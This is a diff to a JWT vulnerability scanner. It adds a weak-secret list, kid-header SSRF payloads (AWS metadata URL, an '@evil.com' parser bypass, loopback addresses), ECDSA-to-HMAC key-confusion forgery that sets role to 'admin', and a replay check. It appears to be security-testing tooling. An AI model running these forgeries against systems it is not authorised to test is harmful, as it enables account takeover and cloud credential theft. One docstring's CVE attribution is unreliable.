@@ -90,6 +90,11 @@ WEAK_SECRETS = [
     "jwt", "token", "access", "private", "public",
     "1234567890", "abcdefg", "mykey", "hmac", "auth",
     "HS256", "default", "example", "demo", "dev",
+    "", "\x00", " ", "null", "undefined",
+    "JWT_SECRET", "SECRET_KEY", "APP_SECRET", "API_KEY",
+    "your-256-bit-secret", "AllYourBase", "keyboard cat",
+    "shhhhh", "my_secret", "super_secret", "mysecretkey",
+    "secretkey", "qwerty", "letmein", "welcome",
 ]
 
 # JWT-like pattern
@@ -160,6 +165,14 @@ class JWTScanner:
                 if kid_result:
                     results.append(kid_result)
 
+            # Test 4b: kid SSRF (remote URL in kid)
+            if "kid" in header:
+                kid_ssrf = await self._test_kid_ssrf(
+                    url, session, jwt_token, header, payload
+                )
+                if kid_ssrf:
+                    results.append(kid_ssrf)
+
             # Test 5: Expired token still accepted
             exp_result = await self._test_expired_token(url, session, jwt_token, payload)
             if exp_result:
@@ -185,6 +198,22 @@ class JWTScanner:
             )
             if claim_result:
                 results.append(claim_result)
+
+            # Test 9: ECDSA key confusion (ES256→HS256)
+            if header.get("alg", "").startswith("ES"):
+                ecdsa_result = await self._test_ecdsa_confusion(
+                    url, session, jwt_token, header, payload
+                )
+                if ecdsa_result:
+                    results.append(ecdsa_result)
+
+            # Test 10: jti replay detection
+            if "jti" in payload:
+                replay_result = await self._test_jti_replay(
+                    url, session, jwt_token
+                )
+                if replay_result:
+                    results.append(replay_result)
 
         return results
 
@@ -385,6 +414,138 @@ class JWTScanner:
                 details=f"Forged token with exp={forged_payload['exp']} (past) accepted",
             )
 
+        return None
+
+    async def _test_kid_ssrf(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, header: dict, payload: dict,
+    ) -> Optional[JWTResult]:
+        """Test kid SSRF — some libraries fetch the key from a remote URL in kid."""
+        parsed = urlparse(url)
+        kid_ssrf_payloads = [
+            (f"http://127.0.0.1:1/{_b64url_encode(b'test')}", "secret", "kid_ssrf_localhost"),
+            (f"http://169.254.169.254/latest/meta-data/", "secret", "kid_ssrf_aws"),
+            (f"https://{parsed.netloc}@evil.com/key", "secret", "kid_ssrf_at_bypass"),
+            (f"http://[::1]/key", "secret", "kid_ssrf_ipv6"),
+        ]
+
+        base_status, base_len = await self._send_with_token(url, session, original_token)
+        if not base_status:
+            return None
+
+        for kid_val, signing_key, technique in kid_ssrf_payloads:
+            forged_payload = payload.copy()
+            forged_payload["exp"] = int(time.time()) + 3600
+            forged = _forge_jwt_hs256(
+                forged_payload, signing_key,
+                header_extra={"kid": kid_val}
+            )
+            forge_status, forge_len = await self._send_with_token(url, session, forged)
+
+            if not forge_status:
+                continue
+
+            # Server tries to fetch from URL → different error than normal auth failure
+            if forge_status >= 500 and base_status < 500:
+                return JWTResult(
+                    url=url, vulnerable=True,
+                    technique=f"JWT kid SSRF ({technique})",
+                    original_token=original_token[:50] + "...",
+                    forged_token=forged[:50] + "...",
+                    confidence=0.70,
+                    details=f"kid={kid_val} caused server error {forge_status} (SSRF likely)",
+                )
+            # Or token accepted
+            if forge_status < 400:
+                return JWTResult(
+                    url=url, vulnerable=True,
+                    technique=f"JWT kid SSRF ({technique})",
+                    original_token=original_token[:50] + "...",
+                    forged_token=forged[:50] + "...",
+                    confidence=0.85,
+                    details=f"kid={kid_val} — forged token accepted",
+                )
+        return None
+
+    async def _test_ecdsa_confusion(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, header: dict, payload: dict,
+    ) -> Optional[JWTResult]:
+        """Test ECDSA key confusion (ES256→HS256).
+
+        Similar to RS256→HS256 but uses the EC public key as HMAC secret.
+        CVE-2022-23529 and similar affect node-jose, PyJWT, etc.
+        """
+        pubkey_data = await self._fetch_public_key_pem(url, session)
+        if not pubkey_data:
+            return None
+
+        # Try to extract EC key components for HMAC signing
+        key_variants = [pubkey_data]
+        try:
+            jwk = json.loads(pubkey_data)
+            # EC keys have x and y coordinates
+            x_val = jwk.get("x", "")
+            y_val = jwk.get("y", "")
+            if x_val:
+                key_variants.append(_b64url_decode(x_val).decode("latin-1"))
+            if x_val and y_val:
+                # Concatenated x||y as key material
+                xy = _b64url_decode(x_val) + _b64url_decode(y_val)
+                key_variants.append(xy.decode("latin-1"))
+        except Exception:
+            pass
+
+        forged_payload = payload.copy()
+        forged_payload["exp"] = int(time.time()) + 3600
+        if "role" in forged_payload:
+            forged_payload["role"] = "admin"
+
+        base_status, _ = await self._send_with_token(url, session, original_token)
+
+        for key_material in key_variants:
+            try:
+                forged = _forge_jwt_hs256(forged_payload, key_material)
+                forge_status, _ = await self._send_with_token(url, session, forged)
+                if forge_status and forge_status < 400:
+                    return JWTResult(
+                        url=url, vulnerable=True,
+                        technique="JWT ECDSA→HS256 algorithm confusion",
+                        original_token=original_token[:50] + "...",
+                        forged_token=forged[:50] + "...",
+                        confidence=0.95,
+                        details="Forged HS256 token with EC public key accepted!",
+                    )
+            except Exception as e:
+                logger.debug(f"ECDSA confusion attempt failed: {e}")
+
+        return None
+
+    async def _test_jti_replay(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str,
+    ) -> Optional[JWTResult]:
+        """Test if jti (JWT ID) is enforced for replay prevention.
+
+        Sends the same token twice in quick succession. If both succeed,
+        jti is not validated (replay is possible).
+        """
+        s1, l1 = await self._send_with_token(url, session, original_token)
+        if not s1 or s1 >= 400:
+            return None
+
+        # Small delay then replay
+        await asyncio.sleep(0.5)
+        s2, l2 = await self._send_with_token(url, session, original_token)
+
+        if s2 and s2 < 400:
+            return JWTResult(
+                url=url, vulnerable=True,
+                technique="JWT jti replay — token reuse accepted",
+                original_token=original_token[:50] + "...",
+                confidence=0.60,
+                details="Same JWT accepted twice — jti not enforced for replay prevention",
+            )
         return None
 
     async def _send_with_token(self, url: str, session: aiohttp.ClientSession,
